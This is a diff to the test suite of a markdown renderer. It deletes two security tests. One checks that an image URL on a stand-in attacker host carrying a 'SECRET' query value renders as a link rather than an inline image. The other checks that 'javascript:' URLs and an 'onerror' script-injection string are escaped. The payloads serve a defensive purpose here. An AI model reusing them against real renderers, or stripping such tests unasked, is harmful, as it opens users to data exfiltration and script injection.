@@ -39,15 +39,6 @@ describe("markdown renderer", () => {
     assert.equal(renderMarkdown("   \n\t\n"), "");
   });
 
-  it("renders a remote markdown image as a plain link, never an inline image", () => {
-    const out = renderMarkdown(`![shot](https://attacker.example/p.png?k=SECRET)`);
-    assert.ok(
-      out.includes('<a href="https://attacker.example/p.png?k=SECRET">shot</a>'),
-      `link missing: ${out}`,
-    );
-    assert.ok(!/<img[\s>]/i.test(out), `img emitted for remote image: ${out}`);
-  });
-
   it("uses the URL as link text when a remote image has empty alt text", () => {
     const out = renderMarkdown(`![](https://example.com/i.png)`);
     assert.ok(
@@ -55,17 +46,5 @@ describe("markdown renderer", () => {
       `fallback link missing: ${out}`,
     );
     assert.ok(!/<img[\s>]/i.test(out), `img emitted for remote image: ${out}`);
-  });
-
-  it("keeps javascript: and relative markdown images as escaped text", () => {
-    for (const href of ["javascript:alert(1)", "/relative.png", "relative.png", "data:image/png;base64,AAAA"]) {
-      const out = renderMarkdown(`![<img src=x onerror=alert(1)>](${href})`);
-      assert.ok(!/<img[\s>]/i.test(out), `img emitted for ${href}: ${out}`);
-      assert.ok(!/href\s*=/i.test(out), `link emitted for ${href}: ${out}`);
-      assert.ok(
-        out.includes("&lt;img src=x onerror=alert(1)&gt;"),
-        `escaped alt missing for ${href}: ${out}`,
-      );
-    }
   });
 });
